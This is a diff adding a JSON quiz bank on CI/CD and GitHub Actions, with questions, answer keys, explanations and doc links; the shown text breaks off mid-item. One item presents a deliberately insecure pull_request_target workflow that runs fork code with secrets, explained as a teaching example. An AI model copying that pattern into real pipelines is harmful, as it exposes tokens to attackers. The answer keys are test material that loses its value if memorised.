@@ -1,0 +1,973 @@
+{
+  "version": 1,
+  "category": "ci-cd",
+  "questions": [
+    {
+      "type": "single",
+      "prompt": "Which description matches **continuous integration** (CI)?",
+      "options": [
+        "Every change that passes its tests is deployed to production automatically, with no manual step",
+        "A dedicated team merges all feature branches into a release branch at the end of each sprint",
+        "Developers merge small changes into a shared branch often, and every merge is built and tested",
+        "A server rebuilds the whole application every night and emails the team a report of failures"
+      ],
+      "correct": [2],
+      "explanation": "**Continuous integration** means committing to a shared repository frequently, with an automated build and test run on every change, so errors surface while the change is small and easy to debug. Deploying every passing change to production is continuous deployment, a later stage. A nightly build finds problems a day late, and an end-of-sprint merge is the big-bang integration CI exists to avoid.",
+      "difficulty": "easy",
+      "tags": ["concepts"],
+      "references": [
+        {
+          "title": "Continuous integration",
+          "url": "https://docs.github.com/en/actions/get-started/continuous-integration"
+        },
+        {
+          "title": "What is CI? - Continuous Integration Explained",
+          "url": "https://aws.amazon.com/devops/continuous-integration/"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "Every merge to `main` is built, tested and deployed to staging automatically. A release manager then clicks a button to send that build to production. Which practice is this?",
+      "options": [
+        "Continuous delivery, because the build is always ready but production needs a manual approval",
+        "Continuous deployment, because the whole path to production is driven by one automated pipeline",
+        "Continuous integration only, because a person must still step in before production",
+        "Trunk-based development, because every change is merged into main before it is released"
+      ],
+      "correct": [0],
+      "explanation": "In **continuous delivery**, every change is built, tested and staged automatically, so a release-ready artifact always exists, but the final push to production is a human decision. Continuous deployment removes that approval: every change that passes the pipeline reaches production on its own. CI covers the build and test stage, which this pipeline goes beyond, and trunk-based development is a branching practice, not a release model.",
+      "difficulty": "easy",
+      "tags": ["concepts"],
+      "references": [
+        {
+          "title": "What is Continuous Delivery?",
+          "url": "https://aws.amazon.com/devops/continuous-delivery/"
+        }
+      ]
+    },
+    {
+      "type": "multiple",
+      "prompt": "Which statements describe **trunk-based development**? Select all that apply.",
+      "options": [
+        "Developers integrate small changes into the main branch frequently, often several times a day",
+        "Each feature lives on its own branch and is merged into main only once it is complete",
+        "A well-maintained automated test suite is what keeps the main branch releasable",
+        "Changes reach the shared branch in small pieces, which lowers the risk of merge conflicts",
+        "Each developer keeps a personal long-lived integration branch and merges it every month"
+      ],
+      "correct": [0, 2, 3],
+      "explanation": "In **trunk-based development** everyone works on one branch (main, or trunk), committing small, incremental changes many times a day. Because nothing stays apart for long, merges are small and conflicts rare, but the approach relies on automated tests and CI to keep main releasable at all times. Building each feature on its own branch until it's done is feature branching, the model trunk-based development is usually contrasted with; teams avoid long-running branches by hiding unfinished work behind feature flags.",
+      "difficulty": "medium",
+      "tags": ["concepts"],
+      "references": [
+        {
+          "title": "Trunk branching strategy - AWS Prescriptive Guidance",
+          "url": "https://docs.aws.amazon.com/prescriptive-guidance/latest/choosing-git-branch-approach/trunk-branching-strategy.html"
+        },
+        {
+          "title": "How Microsoft develops with DevOps",
+          "url": "https://learn.microsoft.com/en-us/devops/develop/how-microsoft-develops-devops"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "A team ships once a month, and each release bundles about 300 changes. Why does Google's SRE guidance favor smaller, more frequent releases?",
+      "options": [
+        "Fewer changes per release make a bad release easier to pinpoint and cheaper to roll back",
+        "Each release then needs far less testing, because a small change rarely breaks anything",
+        "Frequent releases let the team skip canary stages, because each change is so small",
+        "Monthly releases are safer overall; frequent releases only make sense for very small teams"
+      ],
+      "correct": [0],
+      "explanation": "SRE release engineering holds that **frequent releases** mean fewer changes between versions, which makes testing and troubleshooting easier: when something breaks, there are only a few suspects. Smaller release artifacts are also cheaper and easier to roll back, and fixes reach users sooner. Small releases still get the full test suite and a gradual rollout; their size lowers the risk of each one, not the need to verify it.",
+      "difficulty": "medium",
+      "tags": ["concepts"],
+      "references": [
+        {
+          "title": "Google SRE: Role of Release Engineer and Best Practices",
+          "url": "https://sre.google/sre-book/release-engineering/"
+        },
+        {
+          "title": "Google SRE - Canary Release: Deployment Safety and Efficiency",
+          "url": "https://sre.google/workbook/canarying-releases/"
+        }
+      ]
+    },
+    {
+      "type": "multiple",
+      "prompt": "A pull request pipeline runs every check in one 50-minute job, so developers batch changes to avoid waiting. Which changes would give them faster feedback? Select all that apply.",
+      "options": [
+        "Run quick lint and unit checks on every pull request, and the long suites after merge",
+        "Split the work into independent jobs, which GitHub Actions runs in parallel by default",
+        "Cache downloaded dependencies so that each run doesn't fetch them from scratch",
+        "Bundle a week of work into each pull request so the pipeline runs less often",
+        "Drop tests from pull requests and rely on production monitoring to catch bugs"
+      ],
+      "correct": [0, 1, 2],
+      "explanation": "Fast feedback means a developer learns within minutes whether a change broke something. Microsoft's release flow, for example, runs a quick test pass on each pull request and the slower acceptance tests after merge. Jobs without `needs` run **in parallel**, and dependency caching cuts the time spent downloading packages. Bigger batches make each failure harder to trace, and skipping tests only moves the feedback to your users.",
+      "difficulty": "medium",
+      "tags": ["concepts", "pipelines"],
+      "references": [
+        {
+          "title": "How Microsoft develops with DevOps",
+          "url": "https://learn.microsoft.com/en-us/devops/develop/how-microsoft-develops-devops"
+        },
+        {
+          "title": "Understanding GitHub Actions",
+          "url": "https://docs.github.com/en/actions/get-started/understand-github-actions"
+        },
+        {
+          "title": "Dependency caching",
+          "url": "https://docs.github.com/en/actions/concepts/workflows-and-actions/dependency-caching"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "In a GitHub Actions job, what is the difference between a step with `uses` and a step with `run`?",
+      "options": [
+        "uses starts a separate runner for that one step, while run executes on the job's own runner",
+        "uses is for steps that need the checked-out code, while run steps start in an empty directory",
+        "uses runs a reusable action, such as one from a repository, while run executes shell commands",
+        "uses steps always run before any run steps, in whatever order the steps are written in the job"
+      ],
+      "correct": [2],
+      "explanation": "A `uses` step runs an **action**: reusable code from a public repository, a path in your own repository or a Docker image, configured with `with`. A `run` step executes command-line programs in the runner's shell. Both kinds share the job's runner and workspace and, by default, run in the order written, which is why files a build step writes are visible to the next step.",
+      "difficulty": "easy",
+      "tags": ["actions"],
+      "references": [
+        {
+          "title": "Workflow syntax for GitHub Actions: jobs.<job_id>.steps[*].uses",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#jobsjob_idstepsuses"
+        },
+        {
+          "title": "Workflow syntax for GitHub Actions: jobs.<job_id>.steps[*].run",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#jobsjob_idstepsrun"
+        }
+      ]
+    },
+    {
+      "type": "true_false",
+      "prompt": "True or false: a workflow with `on: pull_request` and no `types` filter runs when someone adds a label to an open pull request.",
+      "options": ["True", "False"],
+      "correct": [1],
+      "explanation": "False. With no `types`, `pull_request` only fires for the **opened, synchronize and reopened** activity types: when a pull request is opened or reopened, or its head branch gets new commits. To react to labels, list the type, for example `types: [opened, synchronize, reopened, labeled]`.",
+      "difficulty": "easy",
+      "tags": ["actions"],
+      "references": [
+        {
+          "title": "Events that trigger workflows: pull_request",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#pull_request"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "A feature branch in the same repository has an open pull request with no merge conflicts. You push one new commit to that branch. How many runs of this workflow start?",
+      "code": {
+        "lang": "yaml",
+        "source": "on:\n  push:\n  pull_request:\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v6\n      - run: npm ci && npm test"
+      },
+      "options": [
+        "One, because GitHub merges duplicate events for the same commit into one run",
+        "One, the pull_request run, since push events are ignored while a pull request is open",
+        "None until the pull request is reopened, since synchronize isn't a default activity",
+        "Two: one for the push event and one for the pull request's synchronize activity"
+      ],
+      "correct": [3],
+      "explanation": "Each event that matches `on` starts its own run. Pushing to the branch is a **push** event, and updating a pull request's head branch is also a `pull_request` event with the `synchronize` activity type, one of its defaults. So the same commit is tested twice (the `pull_request` run checks out its merge with the base branch). Teams often limit `push` to `main` with a `branches` filter to avoid the duplicate.",
+      "difficulty": "easy",
+      "tags": ["actions"],
+      "references": [
+        {
+          "title": "Events that trigger workflows: push",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#push"
+        },
+        {
+          "title": "Events that trigger workflows: pull_request",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#pull_request"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "Which push starts this workflow?",
+      "code": {
+        "lang": "yaml",
+        "source": "on:\n  push:\n    branches:\n      - main\n    paths:\n      - \"src/**\""
+      },
+      "options": [
+        "A push to main whose only change is a small edit to docs/README.md",
+        "A push to main that changes both src/app.ts and docs/README.md",
+        "A push to the feature/login branch that changes only src/app.ts",
+        "A push of the tag v1.0.0 on a commit that changes src/app.ts"
+      ],
+      "correct": [1],
+      "explanation": "When a workflow defines both `branches` and `paths`, it runs only when **both filters are satisfied**. A push to main qualifies if at least one changed file matches `src/**`, even when other files changed too. A feature branch fails the branch filter, and because only `branches` is defined (not `tags`), tag pushes don't trigger the workflow at all.",
+      "difficulty": "medium",
+      "tags": ["actions"],
+      "references": [
+        {
+          "title": "Workflow syntax for GitHub Actions: paths and paths-ignore",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#onpushpull_requestpull_request_targetpathspaths-ignore"
+        },
+        {
+          "title": "Workflow syntax for GitHub Actions: on.push branches and tags",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#onpushbranchestagsbranches-ignoretags-ignore"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "On a feature branch, you add `workflow_dispatch:` to a workflow's `on` key and push. The **Run workflow** button doesn't appear in the Actions tab. Why?",
+      "options": [
+        "workflow_dispatch needs at least one entry under inputs before it can be run",
+        "The workflow file must exist on the default branch for workflow_dispatch to trigger",
+        "Only repository admins see the button, and only after enabling it in the settings",
+        "workflow_dispatch can't be combined with push, so the other trigger must be removed"
+      ],
+      "correct": [1],
+      "explanation": "A **workflow_dispatch** event only triggers a run if the workflow file exists on the default branch, and the UI shows the button only then. Merge the change to the default branch first; you can then pick a branch to run it on, and once the workflow has run at least once you can dispatch it against other refs from the API or GitHub CLI. Inputs are optional, and `workflow_dispatch` can sit alongside `push` or any other event.",
+      "difficulty": "medium",
+      "tags": ["actions"],
+      "references": [
+        {
+          "title": "Events that trigger workflows: workflow_dispatch",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#workflow_dispatch"
+        },
+        {
+          "title": "Manually running a workflow",
+          "url": "https://docs.github.com/en/actions/how-tos/manage-workflow-runs/manually-run-a-workflow"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "A `pull_request` workflow checks out the code with `actions/checkout` and its default settings. For an open, mergeable pull request, which commit do the tests run against?",
+      "options": [
+        "A merge commit that combines the head branch with the current base branch",
+        "The latest commit on the head branch, exactly as the author pushed it",
+        "The latest commit on the base branch, since workflow files come from there",
+        "The commit where the head branch was first created from the base branch"
+      ],
+      "correct": [0],
+      "explanation": "For `pull_request`, `GITHUB_REF` is `refs/pull/<number>/merge` and `GITHUB_SHA` is the **merge commit** GitHub creates for the pull request, and `actions/checkout` checks out that ref by default. CI therefore tests the result of merging, which catches breakage caused by changes that landed on the base branch in the meantime. To test only the author's commit, check out `github.event.pull_request.head.sha`.",
+      "difficulty": "medium",
+      "tags": ["actions"],
+      "references": [
+        {
+          "title": "Events that trigger workflows: pull_request",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#pull_request"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "On a Linux runner, what do these two steps print?",
+      "code": {
+        "lang": "yaml",
+        "source": "steps:\n  - name: Prepare\n    run: |\n      export APP_ENV=staging\n      echo \"BUILD_ID=42\" >> \"$GITHUB_ENV\"\n      echo \"first: $APP_ENV $BUILD_ID\"\n  - name: Use\n    run: |\n      echo \"second: $APP_ENV $BUILD_ID\""
+      },
+      "options": [
+        "first: staging with BUILD_ID empty, then second: 42 with APP_ENV empty",
+        "first: staging 42, then second: staging 42 (both variables persist)",
+        "first: staging 42, then second: 42 with APP_ENV empty (export is lost)",
+        "first: staging with BUILD_ID empty, then second: staging 42 (both set)"
+      ],
+      "correct": [0],
+      "explanation": "Each `run` step is a **new shell process**, so `export` only lasts until the step ends. Writing to the `GITHUB_ENV` file sets a variable for the following steps of the job; the step that writes it doesn't see the new value. So the first step has `APP_ENV` but not `BUILD_ID`, and the second has `BUILD_ID` but not `APP_ENV`.",
+      "difficulty": "medium",
+      "tags": ["actions"],
+      "references": [
+        {
+          "title": "Workflow commands for GitHub Actions: Setting an environment variable",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-commands#setting-an-environment-variable"
+        },
+        {
+          "title": "Workflow syntax for GitHub Actions: jobs.<job_id>.steps[*].run",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#jobsjob_idstepsrun"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "On a push to `main`, `npm test` fails. What happens to `deploy` and `notify`?",
+      "code": {
+        "lang": "yaml",
+        "source": "jobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v6\n      - run: npm ci && npm test\n  deploy:\n    needs: test\n    if: github.ref == 'refs/heads/main'\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v6\n      - run: ./deploy.sh\n  notify:\n    needs: [test, deploy]\n    if: always()\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo \"Pipeline finished\""
+      },
+      "options": [
+        "deploy is skipped, and notify runs because always() overrides the failed needs",
+        "deploy runs because its condition is true, and then notify runs after it",
+        "deploy is skipped, and notify is skipped too because deploy didn't succeed",
+        "Both are cancelled as soon as test fails, since jobs in a run share one status"
+      ],
+      "correct": [0],
+      "explanation": "An `if` without a status check function gets an implicit **success()**, so deploy's condition really means `success() && github.ref == 'refs/heads/main'`, which is false once `test` has failed: deploy is skipped. `always()` is a status check function, so it replaces the implicit `success()`, and notify runs even though one job it needs failed and the other was skipped. GitHub suggests `!cancelled()` instead when the job shouldn't run after the workflow is cancelled.",
+      "difficulty": "hard",
+      "tags": ["actions"],
+      "references": [
+        {
+          "title": "Evaluate expressions in workflows and actions: Status check functions",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/expressions#status-check-functions"
+        },
+        {
+          "title": "Workflow syntax for GitHub Actions: jobs.<job_id>.needs",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#jobsjob_idneeds"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "A release workflow on `main` bumps the version, commits and pushes to `main` using `GITHUB_TOKEN` (with `contents: write`). The CI workflow runs on every push to `main`. What happens after this push?",
+      "options": [
+        "CI runs on the new commit, and its run triggers the release workflow again in a loop",
+        "CI runs on the new commit the same way it does for any other push to main",
+        "The push is rejected, because GITHUB_TOKEN can't push to a branch with workflows",
+        "CI doesn't run, because pushes made with GITHUB_TOKEN don't create new workflow runs"
+      ],
+      "correct": [3],
+      "explanation": "Events caused by the repository's **GITHUB_TOKEN** don't start new workflow runs, which keeps a workflow from accidentally triggering itself forever. The exceptions are `workflow_dispatch` and `repository_dispatch`, plus pull requests opened or updated with the token, whose runs wait for approval. If the push must run CI, make it with a GitHub App installation token or a personal access token.",
+      "difficulty": "hard",
+      "tags": ["actions", "secrets"],
+      "references": [
+        {
+          "title": "GITHUB_TOKEN: When GITHUB_TOKEN triggers workflow runs",
+          "url": "https://docs.github.com/en/actions/concepts/security/github_token#when-github_token-triggers-workflow-runs"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "The Node 22 job fails while the other two are still running. With this strategy, what happens to them?",
+      "code": {
+        "lang": "yaml",
+        "source": "jobs:\n  test:\n    runs-on: ubuntu-latest\n    container: node:${{ matrix.node }}\n    strategy:\n      matrix:\n        node: [22, 24, 26]\n    steps:\n      - uses: actions/checkout@v6\n      - run: npm ci && npm test"
+      },
+      "options": [
+        "GitHub cancels them, because fail-fast defaults to true for a matrix",
+        "They keep running, and the workflow is marked failed once they finish",
+        "They pause until someone re-runs the failed Node 22 job and it passes",
+        "They keep running, and their results replace the failed job's result"
+      ],
+      "correct": [0],
+      "explanation": "**fail-fast** applies to the whole matrix and defaults to `true`: when any matrix job fails, GitHub cancels that matrix's in-progress and queued jobs. Set `fail-fast: false` to let every combination finish and see all failures at once, or mark an experimental combination with `continue-on-error` so its failure doesn't cancel the rest.",
+      "difficulty": "easy",
+      "tags": ["actions-advanced"],
+      "references": [
+        {
+          "title": "Workflow syntax for GitHub Actions: jobs.<job_id>.strategy.fail-fast",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#jobsjob_idstrategyfail-fast"
+        },
+        {
+          "title": "Running variations of jobs in a workflow: Handling failures",
+          "url": "https://docs.github.com/en/actions/how-tos/write-workflows/choose-what-workflows-do/run-job-variations#handling-failures"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "`deploy` fails with `ls: cannot access 'dist': No such file or directory`. What is the recommended fix?",
+      "code": {
+        "lang": "yaml",
+        "source": "jobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v6\n      - run: npm ci && npm run build # writes dist/\n  deploy:\n    needs: build\n    runs-on: ubuntu-latest\n    steps:\n      - run: ls dist"
+      },
+      "options": [
+        "Give both jobs the same runs-on label so deploy reuses the machine build used",
+        "Replace needs: build with if: success() so that both jobs share one workspace",
+        "Upload dist with actions/upload-artifact in build, then download it in deploy",
+        "Set working-directory on the ls step so it reads the build job's workspace"
+      ],
+      "correct": [2],
+      "explanation": "Each job gets its **own runner**: on GitHub-hosted runners that's a freshly provisioned machine, so files from `build` aren't on `deploy`'s machine, and a shared label only picks the same kind of runner. Artifacts pass files between the jobs of a workflow: upload `dist` in `build` and download it in `deploy`. The dependency cache is for files reused across runs, such as downloaded packages, and GitHub says the two can't be used interchangeably.",
+      "difficulty": "medium",
+      "tags": ["actions-advanced", "actions"],
+      "references": [
+        {
+          "title": "Store and share data with workflow artifacts: Passing data between jobs",
+          "url": "https://docs.github.com/en/actions/tutorials/store-and-share-data#passing-data-between-jobs-in-a-workflow"
+        },
+        {
+          "title": "Workflow artifacts: Artifacts versus dependency caching",
+          "url": "https://docs.github.com/en/actions/concepts/workflows-and-actions/workflow-artifacts#artifacts-versus-dependency-caching"
+        },
+        {
+          "title": "GitHub-hosted runners",
+          "url": "https://docs.github.com/en/actions/concepts/runners/github-hosted-runners"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "You push commit A to `feature-x`. While its run is in progress, you push commit B to `feature-x` and commit C to `main`. What happens?",
+      "code": {
+        "lang": "yaml",
+        "source": "on: push\nconcurrency:\n  group: ${{ github.workflow }}-${{ github.ref }}\n  cancel-in-progress: true\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v6\n      - run: npm ci && npm test"
+      },
+      "options": [
+        "A's run is cancelled and B's run starts; C's run isn't affected",
+        "B's run waits for A's to finish, then runs; C's run starts right away",
+        "A's and C's runs are cancelled, and only B's run continues",
+        "A's run continues and B's is dropped; C's run starts right away"
+      ],
+      "correct": [0],
+      "explanation": "The group name includes `github.ref`, so each branch gets its own **concurrency group**, and C on main doesn't compete with feature-x. Within feature-x's group, `cancel-in-progress: true` cancels A's in-progress run when B's run arrives. Without it, B would wait as the group's pending run until A finished, and by default a newer pending run would replace it.",
+      "difficulty": "medium",
+      "tags": ["actions-advanced"],
+      "references": [
+        {
+          "title": "Control the concurrency of workflows and jobs",
+          "url": "https://docs.github.com/en/actions/how-tos/write-workflows/choose-when-workflows-run/control-workflow-concurrency"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "This job calls a reusable workflow. The called `deploy.yml` reads `secrets.DEPLOY_TOKEN`, an organization secret this repository can use, and its deploy step fails to authenticate. Why?",
+      "code": {
+        "lang": "yaml",
+        "source": "jobs:\n  deploy:\n    uses: my-org/ci/.github/workflows/deploy.yml@v2\n    with:\n      environment: staging"
+      },
+      "options": [
+        "Reusable workflows can't receive secrets at all, so the token must move to the vars context",
+        "Organization secrets are only visible to workflows stored in the repository that calls them",
+        "A reusable workflow must be called from a step with uses, not directly from the job's uses",
+        "A called workflow only gets the secrets its caller passes, by name or with secrets: inherit"
+      ],
+      "correct": [3],
+      "explanation": "A reusable workflow doesn't see the caller's secrets automatically. The caller passes them explicitly under `secrets:` (for example `DEPLOY_TOKEN: ${{ secrets.DEPLOY_TOKEN }}`) or, within the same organization or enterprise, with **secrets: inherit**. A secret that isn't passed evaluates to an empty string, so the step runs and fails at authentication; marking it `required: true` in `on.workflow_call.secrets` makes the run fail early instead. Reusable workflows are called with `uses` at the job level, as here, never from a step.",
+      "difficulty": "medium",
+      "tags": ["actions-advanced", "secrets"],
+      "references": [
+        {
+          "title": "Reuse workflows: Passing inputs and secrets to a reusable workflow",
+          "url": "https://docs.github.com/en/actions/how-tos/reuse-automations/reuse-workflows#passing-inputs-and-secrets-to-a-reusable-workflow"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "How many jobs does this matrix create, and which of them set `matrix.experimental`?",
+      "code": {
+        "lang": "yaml",
+        "source": "strategy:\n  matrix:\n    os: [ubuntu-latest, windows-latest]\n    node: [22, 24]\n    include:\n      - os: ubuntu-latest\n        experimental: true\n      - os: macos-latest\n        node: 24"
+      },
+      "options": [
+        "6: an extra ubuntu-latest job with experimental is added, plus a macos-latest job",
+        "6: macos-latest joins the os list and runs on both Node versions; ubuntu jobs get experimental",
+        "5: both ubuntu-latest jobs get experimental, and a macos-latest job with Node 24 is added",
+        "4: include only adds keys to existing jobs, so macos-latest is ignored; ubuntu jobs get experimental"
+      ],
+      "correct": [2],
+      "explanation": "An **include** entry is added to every original combination it can join without overwriting a value: `{os: ubuntu-latest, experimental: true}` matches both ubuntu-latest jobs and adds the new key to them. `{os: macos-latest, node: 24}` would overwrite `os` in every original combination, so it becomes a combination of its own. Include never extends the matrix's value lists, so macOS doesn't also run Node 22: 4 + 1 = 5 jobs.",
+      "difficulty": "hard",
+      "tags": ["actions-advanced"],
+      "references": [
+        {
+          "title": "Running variations of jobs in a workflow: Expanding or adding matrix configurations",
+          "url": "https://docs.github.com/en/actions/how-tos/write-workflows/choose-what-workflows-do/run-job-variations#expanding-or-adding-matrix-configurations"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "A push to `main` changes `package-lock.json`. Caches from earlier lockfiles exist on `main` under `Linux-npm-` keys. Assuming the job succeeds, what does this cache step do?",
+      "code": {
+        "lang": "yaml",
+        "source": "- uses: actions/cache@v4\n  id: npm-cache\n  with:\n    path: ~/.npm\n    key: ${{ runner.os }}-npm-${{ hashFiles('**/package-lock.json') }}\n    restore-keys: |\n      ${{ runner.os }}-npm-\n- run: npm ci"
+      },
+      "options": [
+        "Restores nothing, since no key matches exactly, so npm ci downloads everything and then a cache is saved",
+        "Restores the newest Linux-npm- cache, reports cache-hit false, and saves a new cache under the new key",
+        "Restores the newest Linux-npm- cache, then updates that same cache entry in place with the new packages",
+        "Restores the newest Linux-npm- cache, reports cache-hit true, and skips saving since one was found"
+      ],
+      "correct": [1],
+      "explanation": "When `key` has no exact match, the action tries the **restore-keys** as prefixes and restores the most recently created match, so most packages are already in `~/.npm`. That still counts as a cache miss: `cache-hit` is only true for an exact `key` match. Because it was a miss, the action saves a new cache under the full key once the job succeeds. Existing caches are never changed; new contents always mean a new key.",
+      "difficulty": "hard",
+      "tags": ["actions-advanced"],
+      "references": [
+        {
+          "title": "Dependency caching reference: Cache hits and misses",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/dependency-caching#cache-hits-and-misses"
+        },
+        {
+          "title": "Dependency caching reference: Cache key matching",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/dependency-caching#cache-key-matching"
+        }
+      ]
+    },
+    {
+      "type": "true_false",
+      "prompt": "True or false: by default, when a pull request from a fork triggers a `pull_request` workflow, secrets other than `GITHUB_TOKEN` aren't passed to the runner, and `GITHUB_TOKEN` is read-only.",
+      "options": ["True", "False"],
+      "correct": [0],
+      "explanation": "True. The workflow code of a fork's pull request is controlled by someone without write access, so GitHub withholds **secrets** (except `GITHUB_TOKEN`) and gives the token read-only permissions; Dependabot pull requests are treated the same way. A step that needs a secret, such as a deploy or a login to a private registry, gets an empty value on these runs, so fork CI has to work without secrets. (Private repositories can opt in to sending secrets or a write token to fork pull requests in their Actions settings.)",
+      "difficulty": "easy",
+      "tags": ["secrets"],
+      "references": [
+        {
+          "title": "Events that trigger workflows: Workflows in forked repositories",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#workflows-in-forked-repositories"
+        },
+        {
+          "title": "Securely using pull_request_target: Risks of pull_request_target",
+          "url": "https://docs.github.com/en/actions/reference/security/securely-using-pull_request_target#risks-of-pull_request_target"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "On pull requests from branches of the same repository, this labeler step fails with \"Resource not accessible by integration\" when it tries to add a label. Why?",
+      "code": {
+        "lang": "yaml",
+        "source": "on: pull_request\npermissions:\n  contents: read\njobs:\n  label:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/labeler@v6\n        with:\n          repo-token: ${{ secrets.GITHUB_TOKEN }}"
+      },
+      "options": [
+        "Permissions you don't list keep the repository's default setting, and that default is read-only",
+        "GITHUB_TOKEN can never write to pull requests, so the step needs a personal access token",
+        "Listing contents: read sets every permission you didn't list, including pull-requests, to none",
+        "Workflow-level permissions are ignored once a job starts, so they must be set on each job"
+      ],
+      "correct": [2],
+      "explanation": "Once a `permissions` key gives access to any scope, **every unspecified scope is set to none**. Here `pull-requests` is none, so the token can't label the pull request. Add `pull-requests: write` next to `contents: read`, which keeps least privilege: the token holds only the access the job needs. Workflow-level permissions apply to every job that doesn't set its own.",
+      "difficulty": "medium",
+      "tags": ["secrets"],
+      "references": [
+        {
+          "title": "Workflow syntax for GitHub Actions: permissions",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#permissions"
+        },
+        {
+          "title": "Use GITHUB_TOKEN for authentication in workflows",
+          "url": "https://docs.github.com/en/actions/tutorials/authenticate-with-github_token"
+        }
+      ]
+    },
+    {
+      "type": "multiple",
+      "prompt": "A deploy job authenticates to a cloud provider with OpenID Connect (OIDC) instead of a stored access key. Which statements are true? Select all that apply.",
+      "options": [
+        "The job needs the id-token: write permission to request a token from GitHub's OIDC provider",
+        "The cloud provider checks the token's claims, such as its subject, against the trust you set up",
+        "The cloud provider returns a short-lived access token that is only valid for that job",
+        "A long-lived cloud key is still stored as a secret, and the OIDC token encrypts it in transit",
+        "Granting id-token: write also lets the job push commits and create releases in the repository"
+      ],
+      "correct": [0, 1, 2],
+      "explanation": "With **OIDC**, the cloud provider trusts GitHub's identity provider instead of a stored key. The job requests a signed token, which needs `id-token: write`; the cloud checks claims such as the subject (built from the repository and the branch, tag, environment or pull request) against its trust conditions and, if they match, issues a short-lived token that expires with the job. No cloud secret is stored in GitHub, and `id-token: write` only allows fetching the OIDC token, not writing to anything else.",
+      "difficulty": "medium",
+      "tags": ["secrets"],
+      "references": [
+        {
+          "title": "OpenID Connect: Benefits of using OIDC",
+          "url": "https://docs.github.com/en/actions/concepts/security/openid-connect#benefits-of-using-oidc"
+        },
+        {
+          "title": "OpenID Connect reference: Workflow permissions for requesting the OIDC token",
+          "url": "https://docs.github.com/en/actions/reference/security/oidc#workflow-permissions-for-the-requesting-the-oidc-token"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "A maintainer wants tests for pull requests from forks to use a private registry token, so they wrote this workflow, and the repository's Actions policy allows `pull_request_target`. What is the risk?",
+      "code": {
+        "lang": "yaml",
+        "source": "on: pull_request_target\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v6\n      - run: gh pr checkout ${{ github.event.pull_request.number }}\n        env:\n          GH_TOKEN: ${{ github.token }}\n      - run: npm ci && npm test\n        env:\n          NPM_TOKEN: ${{ secrets.NPM_TOKEN }}"
+      },
+      "options": [
+        "None: pull_request_target runs the default branch's workflow, so no code from the fork can run",
+        "The fork's package.json scripts run during npm ci and npm test, with NPM_TOKEN and the base repo's token",
+        "None: secrets are withheld from fork pull requests for every event, so NPM_TOKEN is simply empty",
+        "Only cache poisoning, since the token in this job is always read-only for pull requests from forks"
+      ],
+      "correct": [1],
+      "explanation": "**pull_request_target** runs the workflow file from the base repository's default branch with its secrets and the base repository's `GITHUB_TOKEN` (not forced read-only, as it is for `pull_request` from forks), which is safe only while no code from the pull request runs. `gh pr checkout` replaces the workspace with the fork's code, and `npm ci` and `npm test` then execute its install and test scripts, so an attacker's pull request can steal `NPM_TOKEN` and the token `actions/checkout` left in the git config. GitHub calls this a \"pwn request\": run untrusted code under `pull_request`, and keep secrets away from it. In public repositories, GitHub's default event policy blocks `pull_request_target` unless a policy allows it.",
+      "difficulty": "hard",
+      "tags": ["secrets"],
+      "references": [
+        {
+          "title": "Securely using pull_request_target: Risks of pull_request_target",
+          "url": "https://docs.github.com/en/actions/reference/security/securely-using-pull_request_target#risks-of-pull_request_target"
+        },
+        {
+          "title": "Events that trigger workflows: pull_request_target",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#pull_request_target"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "Why is this step open to script injection through the pull request's title?",
+      "code": {
+        "lang": "yaml",
